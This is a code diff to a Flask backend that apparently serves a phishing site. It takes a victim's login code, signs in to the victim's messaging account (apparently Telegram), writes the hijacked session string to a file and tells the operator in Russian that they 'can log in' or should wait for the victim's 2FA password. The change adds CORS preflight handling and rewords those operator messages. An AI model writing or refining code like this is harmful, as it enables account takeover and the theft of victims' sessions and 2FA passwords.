@@ -59,6 +59,8 @@ def status():
 
 @app.route("/code", methods=["POST", "OPTIONS"])
 def code():
+    if request.method == "OPTIONS":
+        return "", 204
     c = request.json["code"]
     async def go():
         await state["client"].sign_in(state["phone"], c)
@@ -67,10 +69,10 @@ def code():
         s = asyncio.run(go())
         with open("sessions.txt", "a") as f:
             f.write(f"{state['phone']} => {s}\n")
-        notify("Код принят. Сессия сохранена.")
+        notify("Сессия сохранена. Можно заходить.")
         return jsonify({"ok": True, "step": "done"})
     except SessionPasswordNeededError:
-        notify("Требуется пароль 2FA.")
+        notify("Нужен пароль 2FA. Жди ввода на сайте.")
         return jsonify({"ok": True, "step": "password"})
     except Exception as e:
         notify(f"Ошибка: {e}")
